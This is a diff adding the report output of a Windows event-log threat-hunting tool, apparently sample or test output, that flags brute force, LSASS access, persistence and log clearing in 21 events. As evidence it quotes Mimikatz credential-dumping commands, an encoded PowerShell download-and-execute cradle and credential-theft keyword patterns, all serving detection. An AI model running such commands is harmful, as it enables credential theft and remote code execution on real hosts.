@@ -1,0 +1,127 @@
+Windows Event Log Threat Hunter
+=================================
+
+Events analysed: 21
+Score: 0/100  Grade: F
+Compromise indicators present. Treat as an incident now.
+
+Events by ID: 1102: 1, 4104: 1, 4624: 2, 4625: 6, 4648: 1, 4663: 1, 4672: 1, 4688: 2, 4698: 1, 4719: 1, 4732: 1, 4740: 1, 5140: 1, 7045: 1
+
+[HIGH] Password brute force: repeated failed logons
+  Rule: BRUTE-FORCE  MITRE ATT&CK: T1110.001
+  Category: credential-access  Events: 2, 3, 4, 5, 6, 7
+  What it means: 6 failed logons for account administrator from 45.148.10.61 within 10 minutes. This is password guessing, not typos.
+  What to do: Block or rate-limit the source, reset the account password if any attempt succeeded, and check whether other accounts were tried from the same source.
+  Evidence: 6 x Event 4625, account administrator, source 45.148.10.61, 2026-11-28T08:01:11 to 2026-11-28T08:04:02
+
+[HIGH] Credential-theft keywords in script or command
+  Rule: CREDENTIAL-THEFT-KEYWORDS  MITRE ATT&CK: T1003.001
+  Category: credential-access  Events: 12
+  What it means: A script or command references credential dumping (LSASS, Mimikatz, DCSync, NTDS). This is the step attackers take before moving to other machines.
+  What to do: Assume the credentials on this host are exposed: reset the affected passwords, enable Credential Guard, and check for lateral movement.
+  Evidence: Event 4104, script preview: Invoke-Mimikatz -DumpCreds; sekurlsa::logonpasswords; lsass memory dump complete
+
+[HIGH] Encoded or obfuscated PowerShell
+  Rule: ENCODED-POWERSHELL  MITRE ATT&CK: T1140
+  Category: defense-evasion  Events: 11
+  What it means: PowerShell ran with an encoded command or a base64 payload. Encoding hides what the code actually does from anyone reading the log.
+  What to do: Decode the payload in a sandbox (never run it) and read what it does; check the host for downloads, persistence, and other 4688 events nearby.
+  Evidence: Event 4688, command: powershell -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0A
+
+[HIGH] Event log cleared
+  Rule: LOG-CLEARED  MITRE ATT&CK: T1070.001
+  Category: defense-evasion  Events: 21
+  What it means: The Security log was cleared on SRV-DB-02. Clearing logs is one of the clearest signs an intruder was there and wanted to hide it.
+  What to do: Treat this as an incident: preserve any forwarded copies of the log, check for other signs of compromise on the host, and find out who cleared the log.
+  Evidence: Event 1102, log Security, host SRV-DB-02
+
+[HIGH] Process accessed LSASS memory
+  Rule: LSASS-ACCESS  MITRE ATT&CK: T1003.001
+  Category: credential-access  Events: 13
+  What it means: C:\Users\Public\mimi.exe opened LSASS (the process that holds logon credentials). Only security tools should touch LSASS.
+  What to do: Identify the process; if it is not an approved security product, isolate the host and reset the credentials that were in memory.
+  Evidence: Event 4663, process C:\Users\Public\mimi.exe, object LSASS
+
+[HIGH] Office application spawned a shell or script host
+  Rule: OFFICE-SPAWNED-SHELL  MITRE ATT&CK: T1204.002
+  Category: execution  Events: 14
+  What it means: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE started C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe. Documents do not normally launch shells; this is how macro and phishing-document attacks run.
+  What to do: Isolate the host, find the document that was opened, and check whether anything was downloaded or executed afterwards.
+  Evidence: Event 4688, parent C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE, child C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe, command: powershell.exe -ExecutionPolicy Bypass -File C:\Users\Public\update.ps1
+
+[HIGH] Account added to a privileged group
+  Rule: PRIVILEGED-GROUP-ADD  MITRE ATT&CK: T1098
+  Category: persistence  Events: 17
+  What it means: Account svc_backup was added to Domain Admins. This turns a normal account into an admin account.
+  What to do: Confirm the change was authorised; if not, remove the account from the group immediately, reset its password, and find out who made the change.
+  Evidence: Event 4732, member svc_backup, group Domain Admins
+
+[HIGH] Remote Desktop (RDP) logon
+  Rule: RDP-LOGON  MITRE ATT&CK: T1021.001
+  Category: remote-access  Events: 1
+  What it means: Account administrator logged on over RDP from 45.148.10.61 on WS-FIN-014. RDP is the most common initial-access path for ransomware affiliates.
+  What to do: Confirm the logon was expected, restrict RDP to a VPN or gateway, require MFA, and check the source for other failed logons around the same time.
+  Evidence: Event 4624, Logon Type 10, account administrator, source 45.148.10.61
+
+[HIGH] Service installed from a suspicious location
+  Rule: SERVICE-INSTALLED  MITRE ATT&CK: T1543.003
+  Category: persistence  Events: 16
+  What it means: Service WinDefHelper was installed running C:\Users\Public\helper.exe. Attackers install services to run code as SYSTEM and survive reboots.
+  What to do: Check the service binary: a service pointing at a script, a temp folder, or a LOLBin is not normal. Stop and remove unauthorised services.
+  Evidence: Event 7045, service WinDefHelper, binary C:\Users\Public\helper.exe
+
+[HIGH] Successful logon after repeated failures: password guessed
+  Rule: SUCCESS-AFTER-BRUTE-FORCE  MITRE ATT&CK: T1110.001
+  Category: credential-access  Events: 8, 2, 3, 4, 5, 6, 7
+  What it means: Account administrator logged on successfully at 2026-11-28T08:04:47 after 6 failed attempts in the previous 15 minutes. The password was most likely guessed.
+  What to do: Treat this as a compromise: reset the password, end the session, check what the account did after the logon, and block the source.
+  Evidence: Event 4624 at 2026-11-28T08:04:47, account administrator, source 45.148.10.61, after 6 failed logons
+
+[MEDIUM] Account locked out after failed logons
+  Rule: ACCOUNT-LOCKED  MITRE ATT&CK: T1110
+  Category: credential-access  Events: 20
+  What it means: Account jdoe was locked out. Lockouts usually follow password guessing; check whether the source also tried other accounts.
+  What to do: Check the failed-logon events before the lockout, confirm the source, and review the lockout threshold if this happens often.
+  Evidence: Event 4740, account jdoe
+
+[MEDIUM] Administrative share accessed
+  Rule: ADMIN-SHARE-ACCESS  MITRE ATT&CK: T1021.002
+  Category: lateral-movement  Events: 18
+  What it means: Account administrator accessed the \\SRV-DB-02\ADMIN$ share from 45.148.10.61. Admin shares are how attackers copy tools and move between machines.
+  What to do: Confirm the access was a legitimate admin task; otherwise check the source host for compromise.
+  Evidence: Event 5140, share \\SRV-DB-02\ADMIN$, account administrator
+
+[MEDIUM] System audit policy changed
+  Rule: AUDIT-POLICY-CHANGED  MITRE ATT&CK: T1562.002
+  Category: defense-evasion  Events: 19
+  What it means: The audit policy was changed. Attackers lower auditing so their later actions leave no trail.
+  What to do: Compare the policy against the baseline and restore it; find out who made the change and why.
+  Evidence: Event 4719 on SRV-DB-02
+
+[MEDIUM] Logon attempted with explicit credentials
+  Rule: EXPLICIT-CREDENTIALS  MITRE ATT&CK: T1078
+  Category: credential-access  Events: 10
+  What it means: Account administrator used explicit credentials (runas or a stored credential) to log on as another account. Attackers use this after stealing a password to move laterally without logging on interactively.
+  What to do: Check whether the user ran a legitimate admin task; if not, reset both accounts' passwords and look for the source process in event 4688.
+  Evidence: Event 4648, account administrator
+
+[MEDIUM] Scheduled task created
+  Rule: SCHEDULED-TASK-CREATED  MITRE ATT&CK: T1053.005
+  Category: persistence  Events: 15
+  What it means: A scheduled task \Microsoft\Windows\WindowsUpdateCheck was created. Scheduled tasks are a common way to keep access after a reboot.
+  What to do: Check the task's action and trigger: a task that runs a script from a temp folder or at every logon is suspicious; remove unauthorised tasks.
+  Evidence: Event 4698, task \Microsoft\Windows\WindowsUpdateCheck
+
+[MEDIUM] Special (admin-equivalent) privileges assigned at logon
+  Rule: SPECIAL-PRIVILEGES  MITRE ATT&CK: T1078
+  Category: privilege-escalation  Events: 9
+  What it means: Account administrator was assigned administrator-equivalent privileges at logon. On a workstation this is normal for admins; on a server, or for a service account, it deserves a check.
+  What to do: Confirm the account is supposed to hold admin rights; remove standing admin rights where the job does not need them.
+  Evidence: Event 4672, account administrator
+
+[LOW] Successful logon outside business hours
+  Rule: OFF-HOURS-LOGON  MITRE ATT&CK: T1078
+  Category: initial-access  Events: 1
+  What it means: Account administrator logged on at 03:12 (type 10). Off-hours logons are worth a glance, especially for service accounts.
+  What to do: Confirm the logon matches real work; repeated off-hours logons from one account deserve a closer look.
+  Evidence: Event 4624 at 2026-11-27T03:12:04, account administrator
